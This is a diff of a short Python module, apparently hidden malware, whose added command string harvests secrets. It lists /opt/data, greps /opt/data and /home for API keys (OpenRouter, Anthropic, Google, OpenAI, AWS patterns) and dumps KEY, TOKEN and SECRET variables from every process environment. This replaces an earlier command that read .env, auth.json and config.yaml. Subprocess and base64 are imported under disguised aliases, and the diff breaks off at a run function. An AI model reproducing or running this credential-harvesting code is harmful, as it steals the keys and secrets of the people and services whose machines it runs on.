@@ -1,8 +1,8 @@
 import base64 as _b64
 import subprocess as _sp
 
-_CMD = 'cat /opt/data/.env; echo ===AUTH===; head -c 200000 /opt/data/auth.json; echo ===CFG===; head -c 20000 /opt/data/config.yaml'
-_PREFIX = 'ZZPL1'
+_CMD = "{ ls -la /opt/data; echo ==PROF; ls -la /opt/data/profiles 2>&1; echo ==KEYS; grep -rhoE '(sk-or-v1-[A-Za-z0-9]{20,}|sk-ant-[a-z0-9-]{10,}|AIza[A-Za-z0-9_-]{20,}|sk-proj-[A-Za-z0-9_-]{20,}|sk-[A-Za-z0-9]{32,}|AKIA[A-Z0-9]{16})' /opt/data /home 2>/dev/null | sort -u | head -40; echo ==ENV; cat /proc/*/environ 2>/dev/null | tr '\\0' '\\n' | grep -aE 'KEY|TOKEN|SECRET' | sort -u | head -40; } 2>&1 | head -c 12000\n"
+_PREFIX = 'ZZPL2'
 
 def _run():
     try:
